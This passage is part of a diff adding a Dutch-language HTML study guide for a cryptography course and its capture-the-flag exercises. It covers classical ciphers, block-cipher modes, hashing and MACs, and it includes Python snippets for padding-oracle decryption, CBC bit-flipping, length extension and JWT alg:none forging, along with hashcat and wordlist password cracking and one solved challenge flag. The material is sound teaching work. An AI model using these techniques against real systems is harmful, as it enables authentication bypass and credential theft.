+    print(k, "".join(chr((ord(ch)-65-k)%26+65) for ch in ct))   # scan op leesbaar</code></pre>
+<h4>Vigenère (herhalend sleutelwoord)</h4>
+<p class="rec">Herken: letter-shift varieert periodiek.</p>
+<ol class="steps">
+<li>Vind de sleutellengte L: Kasiski (afstanden tussen herhaalde trigrammen, gcd) of index of coincidence.</li>
+<li>Splits de tekst in L kolommen; elke kolom is een Caesar → frequentie-analyse per kolom (meest voorkomende letter ≈ 'E').</li>
+<li>Stel het sleutelwoord samen, ontsleutel. Tool: dcode.fr "Vigenère automatic".</li>
+</ol>
+<h4>Monoalfabetische substitutie</h4>
+<p class="rec">Herken: 1-op-1 letterafbeelding, geen vast patroon.</p>
+<p>Frequentie-analyse (E,T,A,O,N…), korte woorden ("the","a"), dubbele letters. Tool: quipqiup. </p>
+<h4>One-time pad</h4>
+<p>Key = echt random, zo lang als het bericht, 1× gebruikt ⇒ onbreekbaar. Zodra hergebruikt → variatie 1/2.</p>
+</div>
+<div class="card"><h3>Reken-exercise — Salsa20/ChaCha20 quarter-round & initiële state (uit de slides)</h3>
+<p class="rec">Herken: de opgave vraagt je de <b>initiële 64-byte state</b> te berekenen of een <b>quarter-round QR()</b> uit te rekenen (ARX = Add-Rotate-XOR). Dit is een reken-oefening, geen aanval.</p>
+<div class="vars"><b>State:</b> 16 words van 32 bit (4×4). Vaste constanten "expa","nd 3","2-by","te k", dan 8 key-words, teller, nonce. <b>QR(a,b,c,d)</b> werkt met optelling mod 2^32, bit-rotaties en XOR.</div>
+<pre><code>def ROTL(x,n): return ((x &lt;&lt; n) | (x &gt;&gt; (32-n))) &amp; 0xffffffff
+def QR(a,b,c,d):                 # ChaCha20 quarter round
+    a=(a+b)&amp;0xffffffff; d=ROTL(d^a,16)
+    c=(c+d)&amp;0xffffffff; b=ROTL(b^c,12)
+    a=(a+b)&amp;0xffffffff; d=ROTL(d^a, 8)
+    c=(c+d)&amp;0xffffffff; b=ROTL(b^c, 7)
+    return a,b,c,d
+# Salsa20 QR verschilt licht (andere rotatie-constanten 7,9,13,18) - volg de slide exact.
+# Initiële state: constants(4) + key(8) + counter(2/1) + nonce(2/3), elk little-endian word.
+import struct
+def words_le(b): return list(struct.unpack("&lt;%dI"%(len(b)//4), b))</code></pre>
+<p class="tag">Werk de slide-formule letterlijk na; de exam geeft je de key/nonce/counter en vraagt enkele rondes. Little-endian is hier cruciaal (Salsa/ChaCha gebruiken LE, niet BE zoals RSA).</p></div>
+</section>
+<!-- ===== TOPIC 2 BLOCK ===== -->
+<section class="topic" id="t2" data-title="2· Block ciphers">
+<h2>2 · Block ciphers (DES/AES, modes, oracles)</h2>
+<p class="slideref">📑 <b>Slides:</b> deck <b>02 — SymmetricEncryption</b> (DES, AES, en de "block"-modes ECB/CBC/CFB/OFB/CTR) + deck <b>02-Homework-Finite-Fields</b> voor GF(2⁸) en de AES-S-box.</p>
+
+<div class="card"><h3>Basis + variabelen</h3>
+<p>DES: 64-bit blok, 56-bit sleutel (zwak). AES: 128-bit blok, 128/192/256-bit sleutel. De <b>mode</b> hangt blokken aan elkaar — daar zitten de aanvallen.</p>
+<div class="vars"><b>Variabelen:</b> <code>K</code> sleutel, <code>IV</code> init-vector (1 blok), <code>P_i/C_i</code> plaintext/cipher-blok i, <code>Ek/Dk</code> encrypt/decrypt met K.</div>
+<pre><code>from Crypto.Cipher import AES, DES
+from Crypto.Util.Padding import pad, unpad
+AES.new(K, AES.MODE_ECB).decrypt(ct)
+AES.new(K, AES.MODE_CBC, iv).decrypt(ct)
+unpad(pt, 16)   # PKCS#7 verwijderen (16 = blokgrootte AES; 8 voor DES)</code></pre></div>
+
+<div class="card"><h3>Mode-herkenning (cruciaal — bepaalt de aanval)</h3>
+<table><tr><th>Signaal</th><th>Mode</th><th>Formule / gevolg</th></tr>
+<tr><td>identieke 16-byte blokken herhalen in ct; afbeelding blijft herkenbaar</td><td><b>ECB</b></td><td><code>C_i=Ek(P_i)</code> → cut-and-paste, byte-at-a-time</td></tr>
+<tr><td>1 ct-byte flippen → dat blok wordt willekeurig ÉN het volgende krijgt exact die bit-flip</td><td><b>CBC</b></td><td><code>C_i=Ek(P_i⊕C_{i-1})</code> → bit-flip, padding oracle</td></tr>
+<tr><td>1 ct-byte flippen → enkel dat ene plaintext-byte verandert</td><td><b>CTR/OFB/stream</b></td><td><code>C_i=P_i⊕Ek(ctr)</code> → malleability, nonce-reuse</td></tr>
+<tr><td>ct-lengte = pt + padding tot blokveelvoud</td><td>CBC/ECB</td><td>met PKCS#7</td></tr>
+<tr><td>ct-lengte ≈ pt + kleine vaste offset (8/12/16)</td><td>CTR/GCM</td><td>nonce/IV + evt. tag ervoor/achter</td></tr>
+</table></div>
+
+<div class="card"><h3>Variatie 1 — Zwakke/gestandaardiseerde sleutel → brute <span class="pill solved">Key standardisation</span></h3>
+<p class="rec">Herken: "standardised keys", DES/AES, een zichtbare string (namespace) + hex message. Sleutel is afgeleid van iets zichtbaars of komt uit een kleine ruimte.</p>
+<ol class="steps">
+<li>Probeer sleutels afgeleid van de zichtbare string, met padding-varianten: nullen voor/achter, herhaling, afkappen, hoofd/kleine letters, <code>md5(string)[:8]</code>.</li>
+<li>Probeer <code>MODE_ECB</code> en <code>MODE_CBC</code> (IV=nullen of eerste blok).</li>
+<li>Resterende onbekende tekens klein? Brute-force die.</li>
+<li>Check op printbare ASCII / <code>cns{</code>.</li>
+</ol>
+<pre><code>from Crypto.Cipher import DES
+ct = bytes.fromhex("74eb40cf03b84d0b...")
+cands = [b"IOTDEV\x00\x00", b"IOTDEV12", (b"IOTDEV"*2)[:8],
+         hashlib.md5(b"IOTDEV").digest()[:8], bytes(8)]
+for k in cands:
+    try:
+        pt = DES.new(k, DES.MODE_ECB).decrypt(ct)
+        if all(32&lt;=b&lt;127 for b in pt.rstrip(b"\x00")): print(k, pt)
+    except: pass</code></pre></div>
+
+<div class="card"><h3>Variatie 2 — Double encryption, kleine sleutels → Meet-in-the-Middle <span class="pill solved">AES 2 demo</span></h3>
+<p class="rec">Herken: dubbele versleuteling, elke sleutel weinig entropie (bv. 20-bit). Naïef 2^40, MITM maakt er 2·2^20 van.</p>
+<div class="vars"><code>C=E_{K2}(E_{K1}(P))</code> ⇒ <code>E_{K1}(P)=D_{K2}(C)</code>. Tabel links voor alle K1, rechts voor alle K2, zoek de match.</div>
+<ol class="steps">
+<li>Vind een bekend (P-blok, C-blok)-paar. <b>Bestandsheaders zijn goud:</b> BMP <code>"BM"</code>, PNG <code>\x89PNG</code>, JPEG <code>\xFF\xD8\xFF</code>, ZIP <code>PK\x03\x04</code>, PDF <code>%PDF-</code>, GIF <code>GIF89a</code>.</li>
+<li>Bouw tabel <code>{E_{K1}(P):K1}</code> voor alle K1.</li>
+<li>Voor elke K2: <code>D_{K2}(C)</code> opzoeken in de tabel → hit = (K1,K2).</li>
+<li>Ontsleutel de hele ciphertext met beide (in de juiste mode).</li>
+</ol>
+<pre><code>from Crypto.Cipher import AES
+K = lambda s: s.to_bytes(3,"big") + b"\x00"*13      # 20-bit sleutelformaat
+P, C = known_pt_block, known_ct_block               # 16 bytes elk
+tab = {AES.new(K(a),AES.MODE_ECB).encrypt(P): a for a in range(1&lt;&lt;20)}
+for b in range(1&lt;&lt;20):
+    mid = AES.new(K(b),AES.MODE_ECB).decrypt(C)
+    if mid in tab: print("K1",tab[mid],"K2",b); break</code></pre>
+<p class="tag">Geen known plaintext? Gebruik dat de einduitkomst printbaar is: brute K2 (2^20), decrypt één laag, en test per K1 met vroege exit op niet-ASCII; of filter in het midden op structuur.</p></div>
+
+<div class="card"><h3>Variatie 3 — CBC bit-flipping (plaintext sturen zonder sleutel)</h3>
+<p class="rec">Herken: CBC, je wil een byte in de plaintext wijzigen (bv. <code>role=user</code>→<code>admin</code>) en kunt de ciphertext bewerken.</p>
+<p>Omdat <code>P_i = Dk(C_i) ⊕ C_{i-1}</code> propageert een flip in <code>C_{i-1}[j]</code> rechtstreeks naar <code>P_i[j]</code> (het vorige blok wordt wel onleesbaar):</p>
+<pre><code># wil P_i[j]: 'u' -&gt; 'a'
+C = bytearray(ct)
+C[(i-1)*16 + j] ^= (ord('a') ^ ord('u'))
+# eerste blok sturen? flip de IV op dezelfde manier:  IV[j] ^= (ord('a')^ord('u'))</code></pre>
+<div class="ex"><b>Waarom:</b> na decryptie is <code>P_i[j] = Dk(C_i)[j] ⊕ C_{i-1}[j]</code>. XOR je <code>C_{i-1}[j]</code> met <code>('a'^'u')</code>, dan XOR't dat door naar <code>P_i[j]</code>, die dus van 'u' naar 'a' gaat.</div></div>
+
+<div class="card"><h3>Variatie 4 — CBC Padding Oracle (volledig uitgewerkt)</h3>
+<p class="rec">Herken: CBC, en de server geeft een <b>ander</b> antwoord/fout/timing bij "invalid padding" vs "valid padding, andere fout".</p>
+<p>PKCS#7: laatste byte <code>0x04</code> ⇒ laatste 4 bytes zijn <code>0x04</code>. Door het <b>vorige blok</b> byte per byte te varieren en te kijken of padding geldig is, achterhaal je <code>Dk(C_i)</code>, en dan <code>P_i = Dk(C_i) ⊕ C_{i-1}</code> — zonder sleutel.</p>
+<ol class="steps">
+<li>Per doelblok: stuur <code>fake_prev ‖ C_i</code>. Draai het laatste byte van <code>fake_prev</code> (256 gokken) tot padding geldig ⇒ <code>Dk(C_i)[15] = fake_prev[15] ⊕ 0x01</code>.</li>
+<li>Zet nu de staart op padding 0x02, raad byte 14 (padding 0x02 0x02), enz. naar links.</li>
+<li><code>P_i = intermediate ⊕ echte C_{i-1}</code>.</li>
+</ol>
+<pre><code>def decrypt_block(prev, target):          # prev = echte C_{i-1}, target = C_i
+    inter = bytearray(16); pt = bytearray(16)
+    for pad_val in range(1, 17):
+        pos = 16 - pad_val
+        fake = bytearray(16)
+        for i in range(pos+1, 16): fake[i] = inter[i] ^ pad_val
+        for g in range(256):
+            fake[pos] = g
+            if padding_oracle(bytes(fake), target):      # True = padding geldig
+                inter[pos] = g ^ pad_val
+                pt[pos]    = inter[pos] ^ prev[pos]
+                break
+    return bytes(pt)
+# tool: padbuster.  Bron: robertheaton.com/2013/07/29/padding-oracle-attack/</code></pre></div>
+
+<div class="card"><h3>Variatie 5 — ECB cut-and-paste & byte-at-a-time</h3>
+<ul>
+<li><b>Herken ECB:</b> twee identieke 16-byte ct-blokken (de "ECB penguin").</li>
+<li><b>Cut-and-paste:</b> jij controleert (deel van) de plaintext → lijn gewenste stukken op 16-byte grenzen uit en herschik ct-blokken (bv. <code>admin</code>+PKCS7-padding in een eigen blok zetten, dan dat blok op de rolpositie plakken).</li>
+<li><b>Byte-at-a-time:</b> geeft de server <code>Ek(jouw_input ‖ geheim)</code>? Lijn je input zo uit dat 1 onbekend byte van het geheim op een blokgrens valt, en brute-force dat ene byte door het resulterende blok te vergelijken. Herhaal → lek het hele geheim.</li>
+</ul></div>
+
+<div class="card"><h3>Variatie 6 — CTR/GCM nonce-hergebruik & DES weak keys, uitgewerkt <span class="pill">Noncense</span></h3>
+
+<h4>CTR nonce-/counter-hergebruik</h4>
+<ol class="steps">
+<li><b>Waarom:</b> CTR maakt een keystream <code>Ek(nonce‖counter)</code> en XORt die met de plaintext. Dezelfde nonce+counter = dezelfde keystream = two-time pad.</li>
+<li><b>Herstel de keystream</b> waar je known-plaintext hebt: <code>ks = C₁ ⊕ P₁</code>. Ontsleutel daarmee het andere bericht: <code>P₂ = C₂ ⊕ ks</code>.</li>
+<li><b>Of vervals</b> (bit-flipping): verander een bekend bericht naar wat je wilt met <code>C[i] ^= P_oud[i] ^ P_nieuw[i]</code>. Zie topic 1 (two-time pad) voor de volledige aanpak.</li>
+</ol>
+
+<h4>GCM nonce-hergebruik (de "forbidden attack")</h4>
+<ol class="steps">
+<li><b>Waarom gevaarlijk:</b> GCM = CTR voor encryptie + een authenticatie-tag die wordt opgebouwd met een geheime subkey <code>H = Ek(0)</code> via rekenwerk in het eindige veld GF(2¹²⁸). Bij nonce-hergebruik is de encryptie al two-time-pad-breekbaar (zie CTR hierboven), én je kunt <b>H oplossen</b>.</li>
+<li><b>Los H op.</b> Twee berichten met dezelfde nonce geven twee tag-vergelijkingen; het verschil is een polynoom in H over GF(2¹²⁸). Vind de wortels (bijv. met de ontbinding in Sage) → dat is H.</li>
+<li><b>Vervals tags.</b> Met H bekend kun je voor een door jou gekozen (gewijzigde) ciphertext een <i>geldige</i> authenticatie-tag berekenen. Daarmee breek je de integriteit die GCM juist hoort te garanderen.</li>
+</ol>
+<p class="tag">Op een examen zie je GCM-nonce-reuse meestal als "lees het tweede bericht" (dat is gewoon de CTR-stap hierboven); het tag-vervalsen is de theorie-diepgang.</p>
+
+<h4>DES weak keys & zwakke IV</h4>
+<ol class="steps">
+<li><b>DES weak keys:</b> er zijn 4 sleutels waarvoor <code>E_k = D_k</code> (zelf-invers), o.a. all-zero en all-one. Noemt de opgave een "DES weak key", of versleutelt tweemaal met dezelfde sleutel zonder effect? Probeer de 4 bekende weak keys.</li>
+<li><b>Nul/vaste/voorspelbare IV (BEAST-stijl):</b> als de IV niet random is maar voorspelbaar (bijv. hergebruikt of een teller), wordt het eerste blok aanvalbaar — je kunt met gekozen plaintext raden of een blok een bepaalde waarde heeft. Herken: "IV = 0" of "IV = vorige ciphertext".</li>
+</ol></div>
+<div class="card"><h3>AES-internals (als de opgave je een ronde laat uitrekenen)</h3>
+<p class="rec">Herken: "compute SubBytes / MixColumns / one AES round", of een vraag over de S-box. Puur reken-/theorie-exercise.</p>
+<p>Elke ronde (behalve de laatste) bestaat uit 4 stappen op de 4×4 byte-matrix (de "state"):</p>
+<ol class="steps">
+<li><b>SubBytes</b>: vervang elke byte via de S-box (niet-lineaire substitutie; inverse = inverse-S-box).</li>
+<li><b>ShiftRows</b>: rij i wordt i posities naar links geroteerd (rij 0 blijft).</li>
+<li><b>MixColumns</b>: elke kolom ×vaste matrix in GF(2^8) (weggelaten in de laatste ronde).</li>
+<li><b>AddRoundKey</b>: XOR met de rondesleutel (uit de key expansion).</li>
+</ol>
+<p>Decryptie = inverse stappen in omgekeerde volgorde. In code gebruik je gewoon de library; met de hand volg je de slide-tabellen (S-box, ×2/×3 in GF(2^8)).</p>
+<pre><code>from Crypto.Cipher import AES
+# één blok:
+AES.new(key, AES.MODE_ECB).encrypt(block16)        # past alle rondes toe
+# GF(2^8) vermenigvuldigen (voor MixColumns met de hand):
+def gmul(a,b):
+    p=0
+    for _ in range(8):
+        if b&amp;1: p^=a
+        hi=a&amp;0x80; a=(a&lt;&lt;1)&amp;0xff
+        if hi: a^=0x1b                 # reductie-polynoom x^8+x^4+x^3+x+1
+        b&gt;&gt;=1
+    return p</code></pre></div>
+<div class="card"><h3>De overige block-modes (CFB, OFB, XTS)</h3>
+<table><tr><th>Mode</th><th>Werking</th><th>Eigenschap</th></tr>
+<tr><td><b>CFB</b> (Cipher Feedback)</td><td><code>C_i = P_i ⊕ Ek(C_{i-1})</code></td><td>maakt stream-cipher van een block-cipher; zelf-synchroniserend</td></tr>
+<tr><td><b>OFB</b> (Output Feedback)</td><td>keystream <code>O_i=Ek(O_{i-1})</code>, <code>C_i=P_i⊕O_i</code></td><td>stream; fouten propageren niet; nonce-reuse dodelijk (als CTR)</td></tr>
+<tr><td><b>XTS-AES</b></td><td>tweakable, per sector/positie een tweak</td><td>schijfversleuteling; zelfde plaintext op andere positie → andere ct</td></tr>
+</table>
+<p class="tag">CFB/OFB zijn, net als CTR, in de kern XOR-met-keystream → malleable, en nonce/IV-hergebruik breekt ze (zie topic 1/2 two-time pad).</p></div>
+</section>
+<!-- ===== TOPIC 3 HASHING ===== -->
+<section class="topic" id="t3" data-title="3· Hashing">
+<h2>3 · Hashing-algoritmes</h2>
+<p class="slideref">📑 <b>Slides:</b> deck <b>03 — HashFunctions</b> (MD5, "SHA-512 overview", SHA-3/sponge, birthday-aanval).</p>
+
+<div class="card"><h3>Eigenschappen + identificeren op lengte</h3>
+<p><code>H(m)</code> = vaste-lengte vingerafdruk, one-way, collision-resistant. Identificeer:</p>
+<table><tr><th>Hex-lengte</th><th>Bits</th><th>Algoritme</th></tr>
+<tr><td>32</td><td>128</td><td>MD5 (gebroken)</td></tr><tr><td>40</td><td>160</td><td>SHA-1 (gebroken)</td></tr>
+<tr><td>56</td><td>224</td><td>SHA-224</td></tr><tr><td>64</td><td>256</td><td>SHA-256</td></tr>
+<tr><td>96</td><td>384</td><td>SHA-384</td></tr><tr><td>128</td><td>512</td><td>SHA-512</td></tr>
+<tr><td><code>$2b$</code>/<code>$argon2id$</code>/…</td><td>—</td><td>bcrypt/scrypt/argon2 (wachtwoord)</td></tr></table>
+<p class="tag">Tools: <code>hashid</code>, <code>hash-identifier</code>. <code>hashlib.sha256(m).hexdigest()</code>.</p></div>
+
+<div class="card"><h3>Variatie 1 — Zelfgemaakte "hash" omkeren <span class="pill solved">Better Hash</span></h3>
+<p class="rec">Herken: de opgave geeft de <b>broncode</b> van de hash + de output. Zijn alle stappen omkeerbaar (XOR, rotate, +, array-shift), dan draai je het terug.</p>
+<ol class="steps">
+<li>Noteer elke operatie in volgorde.</li>
+<li>Inverse = volgorde omkeren + elke stap vervangen door zijn tegengestelde: XOR is zelf-invers; <code>rol(x,n)</code>↔<code>ror(x,n)</code>; cumulatieve <code>state[i]^=state[i-1]</code> van voor→achter ⇒ terug achter→voor; array links-shift ⇒ rechts-shift.</li>
+<li>Start van de output, pas de inverse rondes toe.</li>
+</ol>
+<div class="ex"><b>De echte opgave (volledig):</b> 8 rondes van (a) <code>state[i]^=(rnd*41+i*17)&amp;0xff</code> dan <code>rol</code>; (b) <code>state[i]^=state[i-1]</code>; (c) array links roteren.
+<pre><code>def rol(x,n): return ((x&lt;&lt;n)|(x&gt;&gt;(8-n)))&amp;0xff
+def ror(x,n): return ((x&gt;&gt;n)|(x&lt;&lt;(8-n)))&amp;0xff
+state=bytearray.fromhex("5f070b54...0efb569aed4ccbd6ba"); L=len(state)
+for rnd in reversed(range(8)):
+    state = state[-1:]+state[:-1]                   # undo links-roteren
+    for i in range(L-1,0,-1): state[i]^=state[i-1]  # undo cumulatieve XOR
+    for i in range(L):
+        state[i]=ror(state[i],(rnd+i)&amp;7); state[i]^=(rnd*41+i*17)&amp;0xff
+print(bytes(state))</code></pre>
+<span class="flag">→ cns{7f91c6f8c3d14af8b9f52d6b7f6e13c4}</span></div></div>
+
+<div class="card"><h3>Variatie 2 — Afgekapte hash → birthday collision <span class="pill net">Secure Bank 2</span></h3>
+<p class="rec">Herken: server bewaart maar een <b>deel</b> van de fingerprint ("not enough space/money"). Met n-bit afkapping vind je een collision in ~2^(n/2) pogingen.</p>
+<table><tr><th>Afkapping</th><th>Collision na ~</th></tr><tr><td>16 bit (4 hex)</td><td>256</td></tr><tr><td>24 bit (6 hex)</td><td>4.096</td></tr><tr><td>32 bit (8 hex)</td><td>65.536</td></tr><tr><td>40 bit (10 hex)</td><td>~1M</td></tr><tr><td>48 bit (12 hex)</td><td>~16M (seconden-minuten)</td></tr></table>
+<p>Varieer een vrij veld terwijl de verplichte velden geldig blijven, tot twee records dezelfde afgekapte hash geven (meestal: zelfde hash, andere betekenis — bv. ander bedrag).</p>
+<pre><code>def canon(p): return json.dumps(p,sort_keys=True,separators=(",",":"),ensure_ascii=True).encode()
+base={"from_account":"SIM-A","to_account":"SIM-B","amount":10,"currency":"EUR","timestamp":"2026-12-17T00:00:00Z"}
+seen={}
+for i in itertools.count():
+    p=dict(base, reference=f"r{i}")
+    fp=hashlib.sha256(canon(p)).digest()[:4]   # zelfde afkapping als de server!
+    if fp in seen: print("collision:", seen[fp], p); break
+    seen[fp]=p</code></pre></div>
+
+<div class="card"><h3>Variatie 3 — Hash chain voorspellen <span class="pill net">Space Race 1</span></h3>
+<p class="rec">Herken: de server vraagt de "volgende code" in een keten, waarbij elke code de hash is van de vorige.</p>
+<p class="w">Kernvalkuil: hash de <b>ruwe bytes</b>, niet de hex-tekst! <code>hashlib.sha256(bytes.fromhex(code)).hexdigest()</code>, NIET <code>code.encode()</code>. Lees de opgave: vaak <code>next = sha256(raw(prev))</code>.</p>
+<pre><code>cur = bytes.fromhex(start_code)
+while True:
+    nxt = hashlib.sha256(cur).digest()     # of hexdigest(), zoals de opgave zegt
+    send(nxt.hex()); cur = nxt</code></pre></div>
+
+<div class="card"><h3>Variatie 4 — Length extension (Merkle–Damgård)</h3>
+<p class="rec">Herken: MAC = <b>kale hash</b> <code>H(secret‖m)</code> (MD5/SHA-1/SHA-256), je kent <code>m</code> en de tag, wil extra data toevoegen (bv. <code>;admin=true</code>).</p>
+<p>Je hervat de hash vanaf zijn eindstate (ná <code>secret‖m‖padding</code>) en voegt <code>extra</code> toe ⇒ geldige <code>H(secret‖m‖pad‖extra)</code> zonder secret. Brute de onbekende secret-lengte (1..64).</p>
+<pre><code>import hlextend
+sha = hlextend.new('sha256')
+newmsg  = sha.extend(b";admin=true", b"origineel_bericht", 16, "originele_mac_hex")
+newhash = sha.hexdigest()
+# secret-lengte onbekend? loop 1..64 en probeer elke (newmsg,newhash) tot server accepteert
+# tool: hashpump</code></pre>
+<p class="w">HMAC is hier NIET kwetsbaar voor (geneste constructie). SHA-3/BLAKE2 ook niet.</p></div>
+
+<div class="card"><h3>Variatie 5 — Netwerkverkeer / digest / collisions</h3>
+<ul>
+<li><b>Hash uit pcap <span class="pill net">Security Cam</span>:</b> hint "non-standard port" ⇒ Wireshark <b>Decode As</b> het juiste protocol (HTTP/RTSP). Follow Stream, vind Basic-Auth (<code>Authorization: Basic base64</code>) of een digest, decode/kraak. Voor RTSP/HTTP Digest (RFC2069): <code>response=MD5(MD5(user:realm:pass):nonce:MD5(method:uri))</code> → offline dict-attack over de wordlist (geen print per poging!).</li>
+<li><b>Volledige MD5/SHA-1 collision</b> (twee verschillende files, zelfde hash): gebruik kant-en-klare generators — corkami/collisions (MD5), SHAttered (SHA-1). Zelf zoeken is onbegonnen.</li>
+<li><b>Wachtwoord-hash kraken:</b> <code>hashcat -m &lt;mode&gt;</code> / <code>john</code> met rockyou.</li>
+</ul></div>
+<div class="card"><h3>Reken-exercise — SHA round-words & SHA-3 sponge (uit de slides)</h3>
+<p class="rec">Herken: "calculate the SHA round words W0–W79", of een vraag over SHA-3/Keccak.</p>
+<ul>
+<li><b>SHA-512 message schedule:</b> de eerste 16 words W0–W15 zijn het 1024-bit blok in 64-bit stukken; daarna <code>W_t = σ1(W_{t-2}) + W_{t-7} + σ0(W_{t-15}) + W_{t-16}</code> (optelling mod 2^64, σ = rotaties+shifts). Volg de slide-formule met de gegeven constanten.</li>
+<li><b>SHA-3 (Keccak):</b> geen Merkle–Damgård maar een <b>sponge</b>: absorbeer (XOR input in de state, pas Keccak-f toe) en squeeze (lees output eruit). Gevolg: SHA-3 is <b>niet</b> kwetsbaar voor length extension (zie T4).</li>
+</ul>
+<pre><code>def ROTR(x,n,w=64): return ((x &gt;&gt; n) | (x &lt;&lt; (w-n))) &amp; ((1&lt;&lt;w)-1)
+def sigma0(x): return ROTR(x,1) ^ ROTR(x,8) ^ (x &gt;&gt; 7)
+def sigma1(x): return ROTR(x,19) ^ ROTR(x,61) ^ (x &gt;&gt; 6)
+W = words16[:]                       # W0..W15 uit het blok
+for t in range(16,80):
+    W.append((sigma1(W[t-2]) + W[t-7] + sigma0(W[t-15]) + W[t-16]) &amp; ((1&lt;&lt;64)-1))</code></pre></div>
+</section>
+<!-- ===== TOPIC 4 MAC ===== -->
+<section class="topic" id="t4" data-title="4· MAC & wachtwoorden">
+<h2>4 · Message Authentication Codes + veilige wachtwoordopslag</h2>
+<p class="slideref">📑 <b>Slides:</b> deck <b>03 — HashFunctions</b> — zelfde deck, latere slides (zoek "HMAC" en MAC).</p>
+
+<div class="card"><h3>Wat is een MAC?</h3>
+<p>MAC = integriteit + authenticiteit: <code>tag=MAC(K,m)</code>; alleen wie K kent maakt/controleert geldige tags. HMAC is de veilige vorm: <code>HMAC(K,m)=H((K⊕opad)‖H((K⊕ipad)‖m))</code>. Gevaarlijk: zelfgemaakte <code>H(secret‖m)</code> (zie length extension, T3).</p>
+<div class="vars"><b>Variabelen:</b> <code>K</code> geheim (meestal onbekend/onnodig), <code>m</code> bericht, <code>tag/signature</code> (vaak in <code>X-Signature</code> of een JWT).</div></div>
+
+<div class="card"><h3>Variatie 1 — Signature-hergebruik / JSON-parsing-mismatch <span class="pill net">Signed, Sealed, Misinterpreted</span></h3>
+<p class="rec">Herken: HMAC over JSON, een geldig gesigneerd verzoek beschikbaar (<code>/challenge</code>), "reuse the signature". Je kent K niet en hoeft K niet te kraken.</p>
+<p>De HMAC dekt <b>exacte bytes</b>. De zwakte zit in het verschil tussen wat getekend is en hoe de app de JSON <b>interpreteert</b>:</p>
+<ol class="steps">
+<li><b>Dubbele keys:</b> stuur een <b>rauwe string</b> (geen Python-dict, die kan geen dubbele keys) met <code>"role"</code> twee keer: <code>{"role":"guest","role":"admin"}</code>. HMAC blijft geldig over de bytes; als signatuur-check en autorisatie elk een andere waarde kiezen (eerste vs laatste) → bypass.</li>
+<li><b>Unicode-escapes:</b> <code>"role"</code> — de ene parser normaliseert, de andere niet.</li>
+<li><b>Extra velden:</b> soms hasht/valideert de check maar een subset; voeg een veld toe dat de autorisatie wél leest.</li>
+<li><b>Content-Type-verwarring:</b> dezelfde data als <code>application/json</code> vs <code>x-www-form-urlencoded</code> triggert een andere parser.</li>
+<li><b>Type-verwarring:</b> <code>"amount":"10"</code> vs <code>10</code>, <code>true</code> vs <code>1</code>.</li>
+<li><b>Timing-onveilige vergelijking</b> (<code>==</code> i.p.v. <code>hmac.compare_digest</code>): byte-voor-byte raden via responstijd (zelden praktisch in een sessie, wel een herkenbaar concept).</li>
+</ol>
+<p>Concreet: haal blob + <code>X-Signature</code> van <code>/challenge</code>, pas de body minimaal aan zodat de <b>bytes voor de HMAC gelijk blijven</b> maar de admin-interpretatie ontstaat, POST naar <code>/vault</code> met dezelfde signature.</p></div>
+
+<div class="card"><h3>Variatie 2 — JWT volledig uitgewerkt <span class="pill net">Token of Trust</span></h3>
+<p class="rec">Herken: 3 base64url-delen <code>header.payload.signature</code>. Guest → admin, zonder serversleutel.</p>
+<div class="vars"><b>Delen:</b> header <code>{"alg":...,"typ":"JWT"}</code>; payload (claims, bv. <code>{"user":"guest","role":"user"}</code>); signature over <code>b64(header)+"."+b64(payload)</code>.</div>
+<p><b>Decodeer eerst:</b></p>
+<pre><code>import base64, json
+pad=lambda s:s+"="*(-len(s)%4)
+h,p,sig = token.split(".")
+print(json.loads(base64.urlsafe_b64decode(pad(h))))   # lees alg
+print(json.loads(base64.urlsafe_b64decode(pad(p))))   # lees claims</code></pre>
+<p><b>Aanvallen op volgorde:</b></p>
+<ol class="steps">
+<li><b>alg:none</b> — header <code>{"alg":"none","typ":"JWT"}</code>, payload <code>"role":"admin"</code>, signature leeg laten (<code>header.payload.</code>).</li>
+<li><b>Niet-geverifieerde claims</b> — server checkt de signature niet/deels → verander gewoon de payload.</li>
+<li><b>alg-confusion RS256→HS256</b> — server tekent met RSA-public, laat HS256 toe → gebruik die publieke sleutel als HMAC-geheim.</li>
+<li><b>Ontbrekende <code>exp</code>-check</b> — oud token blijft geldig.</li>
+<li><b><code>kid</code>/<code>jku</code>/<code>x5u</code>-injectie</b> — header wijst naar een sleutel/URL die jij controleert.</li>
+<li><b>Zwak HS256-secret</b> — <code>hashcat -m 16500 token.txt rockyou.txt</code> of <code>jwt_tool</code> (laatste redmiddel).</li>
+</ol>
+<pre><code>b64u=lambda b:base64.urlsafe_b64encode(b).rstrip(b"=")
+h=b64u(b'{"alg":"none","typ":"JWT"}')
+p=b64u(json.dumps({"user":"guest","role":"admin"},separators=(",",":")).encode())
+token=h+b"."+p+b"."         # let op de afsluitende punt</code></pre></div>
+
+<div class="card"><h3>Variatie 3 — HTTP/RTSP Digest Authentication (offline dict) <span class="pill net">cf. Security Cam</span></h3>
+<p class="rec">Herken: een digest-auth header met <code>realm</code>, <code>nonce</code>, <code>response</code> (uit pcap of server).</p>
+<p>RFC2069 (geen qop): <code>response = MD5( MD5(user:realm:pass) : nonce : MD5(method:uri) )</code>. Brute <code>pass</code> over een wordlist tot de berekende response matcht.</p>
+<pre><code>import hashlib
+H=lambda s:hashlib.md5(s.encode()).hexdigest()
+ha2=H(f"{method}:{uri}")
+for pw in open("rockyou.txt","r",errors="ignore"):
+    pw=pw.strip()
+    if H(f"{H(user+':'+realm+':'+pw)}:{nonce}:{ha2}")==response:
+        print("pass:",pw); break    # geen print per poging in de loop!</code></pre></div>
+
+<div class="card"><h3>Veilige wachtwoordopslag (theorie + herkenning)</h3>
+<table><tr><th>Methode</th><th>Oordeel</th><th>Herken / kraak-mode</th></tr>
+<tr><td>plain / <code>H(pw)</code></td><td class="bad">rainbow tables</td><td>kale md5/sha → <code>-m 0/1400</code></td></tr>
+<tr><td><code>H(salt‖pw)</code></td><td>snel ⇒ brute-forcebaar</td><td>salt naast hash</td></tr>
+<tr><td>PBKDF2</td><td class="good">traag (iteraties)</td><td><code>pbkdf2_sha256$...</code> → <code>-m 10900</code></td></tr>
+<tr><td>bcrypt</td><td class="good">traag + salt</td><td><code>$2b$12$...</code> → <code>-m 3200</code></td></tr>
+<tr><td>scrypt/Argon2</td><td class="good">traag + geheugen-hard</td><td><code>$argon2id$...</code></td></tr></table>
+<ul>
+<li><b>Salt</b>: per-gebruiker random, tegen rainbow tables & gelijke hashes.</li>
+<li><b>Pepper</b>: globaal geheim, apart van de DB bewaard.</li>
+<li><b>Timing-safe</b>: <code>hmac.compare_digest</code>, nooit <code>==</code>.</li>
+</ul></div>
+<div class="card"><h3>CMAC & Authenticated Encryption (CCM, GCM) — uit de slides</h3>
